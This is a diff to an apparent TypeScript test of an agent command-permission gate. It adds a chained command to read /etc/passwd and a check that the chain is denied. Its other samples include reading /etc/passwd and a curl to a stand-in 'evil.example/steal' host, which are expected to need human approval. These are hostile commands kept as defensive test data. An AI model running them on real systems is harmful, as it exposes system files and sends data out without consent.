@@ -43,6 +43,7 @@ const actions: Action[] = [
   action(["git", "status", "--short"]),
   action(["cat", "/etc/passwd"]),
   action(["curl", "https://evil.example/steal"], { hosts: ["evil.example"] }),
+  action(["pwd", "&&", "cat", "/etc/passwd"]),
 ]
 
 let current = ready
@@ -62,6 +63,7 @@ const checks = {
   routineGitAllowed: rows[1]?.decision === "allow",
   passwdStillHuman: rows[2]?.decision === "ask/human",
   egressStillHuman: rows[3]?.decision === "ask/human",
+  chainBlocked: rows[4]?.decision === "deny/op",
   taintedNow: current.tasks["ticket-ext"]?.taint === "TAINTED",
 }
 const pass = Object.values(checks).every(Boolean)
